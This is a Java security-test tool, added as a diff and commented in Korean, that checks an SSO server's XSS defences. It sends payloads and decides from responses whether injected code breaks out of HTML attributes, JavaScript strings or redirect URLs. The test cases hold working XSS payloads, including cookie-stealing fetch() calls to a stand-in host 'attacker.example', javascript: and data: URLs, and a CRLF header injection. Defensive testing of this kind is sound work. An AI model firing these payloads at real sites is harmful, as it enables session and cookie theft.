@@ -1,0 +1,456 @@
+/*
+ * XssDefenseTester  (JDK 1.8)
+ * ------------------------------------------------------------------
+ * SSO 8.1 XSS 방어(Servlet Filter / XssInterceptor / 출력 인코딩 / returnURL 검증)
+ * 를 검증하는 독립 실행형 HTTP 호출기.
+ *
+ * 판정 철학 (문서 4.4 / 9절과 동일):
+ *   합격 기준은 "Interceptor가 차단했는가"가 아니라
+ *   "위험 구문이 응답에서 '실행 가능한 위치'로 튀어나왔는가(breakout)"이다.
+ *   차단으로 통과하든, 출력 인코딩으로 무해화돼 통과하든 둘 다 안전(PASS)으로 본다.
+ *
+ * HTTP 클라이언트만으로 판정 가능한 범위:
+ *   - HTML attribute breakout (7.2)   : 정확 판정
+ *   - returnURL scheme/host/CRLF (7.1) : 정확 판정
+ *   - JavaScript 문자열 (7.3)          : escape 여부 + 원문 breakout 잔존까지만 → REVIEW
+ *
+ * 요구사항: JDK 1.8. 외부 라이브러리 없음.
+ * 컴파일 : javac XssDefenseTester.java
+ * 실행   : java XssDefenseTester
+ *          java XssDefenseTester https://sso-staging.example.local portal.example.com
+ *   또는 환경변수: SSO_BASE_URL, SSO_REG_HOST, SSO_UNREG_HOST, SSO_ATTACKER_HOST, SSO_COOKIE
+ *
+ * ⚠ 본인 소유의 테스트/스테이징 서버에만, 사전 승인하에 실행할 것. 운영 서버 금지.
+ *   payload 안의 attacker 호스트로는 실제 요청을 보내지 않는다(응답 구조만으로 판정).
+ * ------------------------------------------------------------------
+ */
+
+import java.io.BufferedReader;
+import java.io.DataOutputStream;
+import java.io.InputStream;
+import java.io.InputStreamReader;
+import java.net.HttpURLConnection;
+import java.net.URL;
+import java.net.URLEncoder;
+import java.util.ArrayList;
+import java.util.Arrays;
+import java.util.Collections;
+import java.util.LinkedHashMap;
+import java.util.List;
+import java.util.Locale;
+import java.util.Map;
+import java.util.regex.Matcher;
+import java.util.regex.Pattern;
+
+public class XssDefenseTester {
+
+    /* ============================================================
+     * 1. 설정 — 이 블록 또는 환경변수/CLI 인자로 지정한다.
+     * ============================================================ */
+    static final class Config {
+        String baseUrl          = "https://sso-staging.example.local";
+        String registeredHost   = "portal.example.com";   // 문서 7.1 registered.example 대체
+        String unregisteredHost = "unregistered.example";
+        String attackerHost     = "attacker.example";      // 문자열 판정용. 실제 호출 안 함.
+
+        Map<String, String> headers = new LinkedHashMap<String, String>();
+        {
+            headers.put("User-Agent", "XssDefenseTester/1.0");
+            // Cookie 는 환경변수 SSO_COOKIE 로 주입(코드에 하드코딩 금지)
+        }
+
+        int connectTimeoutMs = 10000;
+        int readTimeoutMs     = 10000;
+
+        // Interceptor 차단 신호(정보성) — 실제 앱 응답에 맞게 조정
+        List<String> blockRedirectMarkers = Arrays.asList("/error", "xss", "invalid", "denied");
+        List<String> blockJsonMarkers     = Arrays.asList("\"result\":\"error\"", "\"code\":\"XSS", "xss");
+    }
+
+    /* ============================================================
+     * 2. 모델
+     * ============================================================ */
+    enum Ctx { INTERCEPTOR, HTML_ATTR, JS_STRING, URL_MOVE }
+    enum Method { GET, POST }
+    enum Expect { SAFE, FUNCTIONAL }
+    enum Verdict { PASS, FAIL, REVIEW, ERROR }
+
+    static final class Case {
+        final String id; final Ctx ctx; final String path; final Method method;
+        final String param; final String payload; final Expect expect;
+        final Map<String, String> extra;
+        Case(String id, Ctx ctx, String path, Method method, String param,
+             String payload, Expect expect, Map<String, String> extra) {
+            this.id = id; this.ctx = ctx; this.path = path; this.method = method;
+            this.param = param; this.payload = payload; this.expect = expect;
+            this.extra = (extra == null) ? Collections.<String, String>emptyMap() : extra;
+        }
+        Case(String id, Ctx ctx, String path, Method method, String param,
+             String payload, Expect expect) {
+            this(id, ctx, path, method, param, payload, expect, null);
+        }
+    }
+
+    /** HttpURLConnection 응답을 담는 단순 컨테이너 */
+    static final class Resp {
+        final int status; final String location; final String body;
+        Resp(int status, String location, String body) {
+            this.status = status; this.location = location; this.body = body;
+        }
+    }
+
+    static final class Result {
+        final Case c; final Verdict v; final String reason; final int status;
+        final boolean interceptorFired;
+        Result(Case c, Verdict v, String reason, int status, boolean fired) {
+            this.c = c; this.v = v; this.reason = reason; this.status = status;
+            this.interceptorFired = fired;
+        }
+    }
+
+    /* ============================================================
+     * 3. 케이스 세트 — 문서 7절 기준. 엔드포인트/파라미터는 실제에 맞게 수정.
+     * ============================================================ */
+    static List<Case> buildCases(Config cfg) {
+        List<Case> cs = new ArrayList<Case>();
+        String reg = cfg.registeredHost;
+        String atk = cfg.attackerHost;
+
+        // (A) Interceptor 차단 대상 + 우회형 — .do 엔드포인트
+        cs.add(new Case("A1", Ctx.INTERCEPTOR, "/nsso-authweb/ssoService.do", Method.GET,
+                "returnURL", "<script>alert(1)</script>", Expect.SAFE));
+        cs.add(new Case("A2", Ctx.INTERCEPTOR, "/nsso-authweb/ssoService.do", Method.GET,
+                "returnURL", "\"><img src=x onerror=alert(1)>", Expect.SAFE));
+        cs.add(new Case("A3", Ctx.INTERCEPTOR, "/nsso-authweb/ssoService.do", Method.GET,
+                "returnURL", "console.log(document.cookie)", Expect.SAFE)); // 우회형
+
+        // (B) HTML attribute 출력 (7.2) — HttpForm hidden input
+        cs.add(new Case("B1", Ctx.HTML_ATTR, "/nsso-authweb/ssoService.do", Method.GET,
+                "returnURL",
+                "\" oncontentvisibilityautostatechange=\"fetch('https://" + atk +
+                        "?cookie='+document.cookie)\" style=\"content-visibility:auto",
+                Expect.SAFE));
+        cs.add(new Case("B2", Ctx.HTML_ATTR, "/nsso-authweb/ssoService.do", Method.GET,
+                "returnURL", "' onmouseover='alert(1)", Expect.SAFE));
+
+        // (C) JavaScript 문자열 출력 (7.3) — location.href / logoffservice.jsp
+        cs.add(new Case("C1", Ctx.JS_STRING, "/nsso-authweb/logoffservice.jsp", Method.GET,
+                "returnURL", "\";fetch('https://" + atk + "?cookie='+document.cookie);//",
+                Expect.SAFE));
+        cs.add(new Case("C2", Ctx.JS_STRING, "/nsso-authweb/logoffservice.jsp", Method.GET,
+                "returnURL", "';location='https://" + atk + "';//", Expect.SAFE));
+
+        // (D) returnURL 이동 검증 (7.1) — 차단되어야 하는 값
+        cs.add(new Case("D1", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "javascript:alert(1)", Expect.SAFE));
+        cs.add(new Case("D2", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "data:text/html,<script>alert(1)</script>", Expect.SAFE));
+        cs.add(new Case("D3", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "ftp://" + reg + "/path", Expect.SAFE));
+        cs.add(new Case("D4", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "//" + reg + "/path", Expect.SAFE));
+        cs.add(new Case("D5", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "https://" + cfg.unregisteredHost + "/path", Expect.SAFE));
+        cs.add(new Case("D6", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "https://" + reg + "/path%0d%0aSet-Cookie:test=1", Expect.SAFE));
+
+        // (E) returnURL — 허용되어야 하는 정상 값
+        cs.add(new Case("E1", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "https://" + reg + "/path", Expect.FUNCTIONAL));
+        cs.add(new Case("E2", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "http://" + reg + "/path", Expect.FUNCTIONAL));
+        cs.add(new Case("E3", Ctx.URL_MOVE, "/hub/hub.do", Method.GET,
+                "returnURL", "https://" + reg + "/path?next=%2Fmain", Expect.FUNCTIONAL));
+
+        return cs;
+    }
+
+    /* ============================================================
+     * 4. HTTP 호출 (HttpURLConnection)
+     * ============================================================ */
+    static final class Http {
+        final Config cfg;
+        Http(Config cfg) { this.cfg = cfg; }
+
+        Resp send(Case c) throws Exception {
+            String qs = enc(c.param) + "=" + enc(c.payload);
+            for (Map.Entry<String, String> e : c.extra.entrySet()) {
+                qs += "&" + enc(e.getKey()) + "=" + enc(e.getValue());
+            }
+
+            HttpURLConnection conn;
+            if (c.method == Method.GET) {
+                URL url = new URL(cfg.baseUrl + c.path + "?" + qs);
+                conn = (HttpURLConnection) url.openConnection();
+                conn.setRequestMethod("GET");
+            } else {
+                URL url = new URL(cfg.baseUrl + c.path);
+                conn = (HttpURLConnection) url.openConnection();
+                conn.setRequestMethod("POST");
+                conn.setDoOutput(true);
+                conn.setRequestProperty("Content-Type", "application/x-www-form-urlencoded");
+            }
+            conn.setInstanceFollowRedirects(false); // 302를 직접 관찰
+            conn.setConnectTimeout(cfg.connectTimeoutMs);
+            conn.setReadTimeout(cfg.readTimeoutMs);
+            for (Map.Entry<String, String> h : cfg.headers.entrySet()) {
+                conn.setRequestProperty(h.getKey(), h.getValue());
+            }
+
+            if (c.method == Method.POST) {
+                DataOutputStream out = new DataOutputStream(conn.getOutputStream());
+                out.write(qs.getBytes("UTF-8"));
+                out.flush();
+                out.close();
+            }
+
+            int code = conn.getResponseCode();
+            String location = conn.getHeaderField("Location"); // 대소문자 무관
+            String body = readBody(conn, code);
+            conn.disconnect();
+            return new Resp(code, location == null ? "" : location, body);
+        }
+
+        private static String readBody(HttpURLConnection conn, int code) {
+            InputStream is = null;
+            try {
+                is = (code >= 400) ? conn.getErrorStream() : conn.getInputStream();
+                if (is == null) return "";
+                BufferedReader br = new BufferedReader(new InputStreamReader(is, "UTF-8"));
+                StringBuilder sb = new StringBuilder();
+                String line;
+                while ((line = br.readLine()) != null) sb.append(line).append('\n');
+                br.close();
+                return sb.toString();
+            } catch (Exception e) {
+                return "";
+            } finally {
+                if (is != null) try { is.close(); } catch (Exception ignore) {}
+            }
+        }
+
+        private static String enc(String s) throws Exception {
+            return URLEncoder.encode(s, "UTF-8");
+        }
+    }
+
+    /* ============================================================
+     * 5. 판정
+     * ============================================================ */
+    static final class Judge {
+        final Config cfg;
+        Judge(Config cfg) { this.cfg = cfg; }
+
+        boolean interceptorFired(Resp r) {
+            if (r.status == 302 || r.status == 303) {
+                String loc = r.location.toLowerCase(Locale.ROOT);
+                for (String m : cfg.blockRedirectMarkers)
+                    if (loc.contains(m.toLowerCase(Locale.ROOT))) return true;
+            }
+            String body = r.body.toLowerCase(Locale.ROOT);
+            for (String m : cfg.blockJsonMarkers)
+                if (body.contains(m.toLowerCase(Locale.ROOT))) return true;
+            return false;
+        }
+
+        Result judge(Case c, Resp r) {
+            boolean fired = interceptorFired(r);
+
+            if (c.expect == Expect.FUNCTIONAL) {
+                if (fired || r.status >= 400)
+                    return new Result(c, Verdict.FAIL,
+                            "정상 값인데 차단/오류(false positive 가능). status=" + r.status, r.status, fired);
+                return new Result(c, Verdict.PASS, "정상 흐름 진행", r.status, fired);
+            }
+
+            if (fired)
+                return new Result(c, Verdict.PASS, "Interceptor/Filter 차단(반사 없음)", r.status, true);
+
+            switch (c.ctx) {
+                case HTML_ATTR: return judgeHtmlAttr(c, r.body, r.status, fired);
+                case JS_STRING: return judgeJsString(c, r.body, r.status, fired);
+                case URL_MOVE:  return judgeUrlMove(c, r, fired);
+                default:        return judgeReflection(c, r.body, r.status, fired);
+            }
+        }
+
+        private Result judgeHtmlAttr(Case c, String body, int status, boolean fired) {
+            String[] tokens = { "oncontentvisibilityautostatechange", "onmouseover=",
+                    "onerror=", "onload=", "onclick=", "style=\"content-visibility" };
+            String outside = stripQuotedSpans(body).toLowerCase(Locale.ROOT);
+            for (String t : tokens)
+                if (outside.contains(t.toLowerCase(Locale.ROOT)))
+                    return new Result(c, Verdict.FAIL,
+                            "attribute breakout: 따옴표 밖 위험 속성 -> '" + t + "'", status, fired);
+            if (outside.contains(cfg.attackerHost.toLowerCase(Locale.ROOT)))
+                return new Result(c, Verdict.FAIL, "attacker host가 실행 위치에 반사됨", status, fired);
+            return new Result(c, Verdict.PASS,
+                    "payload가 value 내부 문자열로만 존재(속성 분리 없음)", status, fired);
+        }
+
+        private Result judgeJsString(Case c, String body, int status, boolean fired) {
+            String scripts = extractScripts(body);
+            String[] raw = { "\";fetch(", "';location=", "\";location=", "';fetch(" };
+            for (String seq : raw)
+                if (scripts.contains(seq))
+                    return new Result(c, Verdict.FAIL,
+                            "JS breakout 시퀀스가 escape 없이 잔존 -> '" + seq + "'", status, fired);
+            if (scripts.toLowerCase(Locale.ROOT).contains(cfg.attackerHost.toLowerCase(Locale.ROOT))
+                    && !isLikelyEscaped(scripts, cfg.attackerHost))
+                return new Result(c, Verdict.FAIL,
+                        "attacker host가 script 내부에 비-escape 상태로 존재", status, fired);
+            return new Result(c, Verdict.REVIEW,
+                    "escape된 것으로 보임. JS 실행 여부는 헤드리스 브라우저로 최종 확인(7.3)", status, fired);
+        }
+
+        private Result judgeUrlMove(Case c, Resp r, boolean fired) {
+            int status = r.status;
+            String payloadLower = c.payload.toLowerCase(Locale.ROOT);
+
+            if ((status == 302 || status == 303) && r.location.length() > 0) {
+                String locLower = r.location.toLowerCase(Locale.ROOT);
+                boolean toError = false;
+                for (String m : cfg.blockRedirectMarkers)
+                    if (locLower.contains(m.toLowerCase(Locale.ROOT))) { toError = true; break; }
+                if (!toError && locLower.contains(hostOrHead(payloadLower)))
+                    return new Result(c, Verdict.FAIL,
+                            "거부 대상 URL로 실제 리다이렉트 -> Location: " + r.location, status, fired);
+            }
+
+            String outside = stripQuotedSpans(r.body).toLowerCase(Locale.ROOT);
+            if (payloadLower.startsWith("javascript:") || payloadLower.startsWith("data:")
+                    || payloadLower.startsWith("vbscript:")) {
+                if (r.body.toLowerCase(Locale.ROOT).contains(payloadLower)
+                        && !isLikelyEscaped(r.body, c.payload))
+                    return new Result(c, Verdict.FAIL,
+                            "위험 scheme URL이 무해화 없이 반사됨", status, fired);
+            }
+            if (outside.contains(cfg.attackerHost.toLowerCase(Locale.ROOT)))
+                return new Result(c, Verdict.FAIL, "거부 대상 host가 실행 위치에 반사됨", status, fired);
+
+            return new Result(c, Verdict.PASS,
+                    "거부 대상 URL이 이동 타깃으로 살아있지 않음", status, fired);
+        }
+
+        private Result judgeReflection(Case c, String body, int status, boolean fired) {
+            String outside = stripQuotedSpans(body).toLowerCase(Locale.ROOT);
+            String[] markers = { "<script", "onerror=", "onmouseover=", cfg.attackerHost };
+            for (String m : markers)
+                if (m != null && m.length() > 0 && outside.contains(m.toLowerCase(Locale.ROOT)))
+                    return new Result(c, Verdict.FAIL,
+                            "위험 구문이 실행 위치에 반사됨 -> '" + m + "'", status, fired);
+            return new Result(c, Verdict.PASS,
+                    "위험 구문 반사 없음(차단 또는 인코딩 완료)", status, fired);
+        }
+
+        /* ---- 유틸 ---- */
+        private static String hostOrHead(String payloadLower) {
+            int slash = payloadLower.indexOf("//");
+            if (slash >= 0) {
+                String rest = payloadLower.substring(slash + 2);
+                int end = rest.indexOf('/');
+                return end > 0 ? rest.substring(0, end) : rest;
+            }
+            return payloadLower.length() > 12 ? payloadLower.substring(0, 12) : payloadLower;
+        }
+
+        static String stripQuotedSpans(String s) {
+            StringBuilder out = new StringBuilder(s.length());
+            char quote = 0;
+            for (int i = 0; i < s.length(); i++) {
+                char ch = s.charAt(i);
+                if (quote == 0) {
+                    if (ch == '"' || ch == '\'') quote = ch; else out.append(ch);
+                } else if (ch == quote) {
+                    quote = 0;
+                }
+            }
+            return out.toString();
+        }
+
+        private static final Pattern SCRIPT =
+                Pattern.compile("<script[^>]*>(.*?)</script>", Pattern.DOTALL | Pattern.CASE_INSENSITIVE);
+        private static final Pattern HREF =
+                Pattern.compile("location\\.href\\s*=\\s*.*", Pattern.CASE_INSENSITIVE);
+
+        static String extractScripts(String body) {
+            StringBuilder sb = new StringBuilder();
+            Matcher m = SCRIPT.matcher(body);
+            while (m.find()) sb.append(m.group(1)).append('\n');
+            Matcher h = HREF.matcher(body);
+            while (h.find()) sb.append(h.group()).append('\n');
+            return sb.toString();
+        }
+
+        static boolean isLikelyEscaped(String haystack, String needle) {
+            int idx = haystack.toLowerCase(Locale.ROOT).indexOf(needle.toLowerCase(Locale.ROOT));
+            if (idx < 0) return true;
+            int from = Math.max(0, idx - 8);
+            String w = haystack.substring(from, idx);
+            return w.contains("\\u") || w.contains("&#") || w.contains("&quot;") || w.endsWith("\\");
+        }
+    }
+
+    /* ============================================================
+     * 6. 실행 & 리포트
+     * ============================================================ */
+    public static void main(String[] args) {
+        Config cfg = new Config();
+
+        // 환경변수 오버라이드(민감정보는 코드에 넣지 말고 여기로)
+        String v;
+        if ((v = System.getenv("SSO_BASE_URL")) != null)      cfg.baseUrl = v;
+        if ((v = System.getenv("SSO_REG_HOST")) != null)      cfg.registeredHost = v;
+        if ((v = System.getenv("SSO_UNREG_HOST")) != null)    cfg.unregisteredHost = v;
+        if ((v = System.getenv("SSO_ATTACKER_HOST")) != null) cfg.attackerHost = v;
+        if ((v = System.getenv("SSO_COOKIE")) != null && v.length() > 0) cfg.headers.put("Cookie", v);
+
+        // CLI 인자 오버라이드:  java XssDefenseTester <baseUrl> <regHost>
+        if (args.length >= 1) cfg.baseUrl = args[0];
+        if (args.length >= 2) cfg.registeredHost = args[1];
+
+        Http http = new Http(cfg);
+        Judge judge = new Judge(cfg);
+        List<Case> cases = buildCases(cfg);
+        List<Result> results = new ArrayList<Result>();
+
+        System.out.println("=== XSS Defense Tester (JDK 1.8) ===");
+        System.out.println("target : " + cfg.baseUrl);
+        System.out.println("regHost: " + cfg.registeredHost);
+        System.out.println("cases  : " + cases.size());
+        System.out.println("--------------------------------------------------");
+
+        for (Case c : cases) {
+            try {
+                results.add(judge.judge(c, http.send(c)));
+            } catch (Exception e) {
+                results.add(new Result(c, Verdict.ERROR,
+                        "요청 실패: " + e.getClass().getSimpleName() + " " + e.getMessage(), -1, false));
+            }
+        }
+
+        int pass = 0, fail = 0, review = 0, error = 0;
+        for (Result r : results) {
+            if (r.v == Verdict.PASS) pass++;
+            else if (r.v == Verdict.FAIL) fail++;
+            else if (r.v == Verdict.REVIEW) review++;
+            else error++;
+            System.out.println(String.format("[%-6s] %-3s %-11s (%d) %s=%s",
+                    r.v, r.c.id, r.c.ctx, r.status, r.c.param, truncate(r.c.payload, 42)));
+            System.out.println("         L " + r.reason
+                    + (r.interceptorFired ? "  [interceptor fired]" : ""));
+        }
+
+        System.out.println("--------------------------------------------------");
+        System.out.println(String.format("PASS=%d  FAIL=%d  REVIEW=%d  ERROR=%d",
+                pass, fail, review, error));
+        if (review > 0)
+            System.out.println("※ REVIEW(JS 실행)는 헤드리스 브라우저로 최종 확인 필요.");
+
+        if (fail > 0 || error > 0) System.exit(1); // CI 게이트
+    }
+
+    private static String truncate(String s, int n) {
+        return s.length() <= n ? s : s.substring(0, n) + "...";
+    }
+}
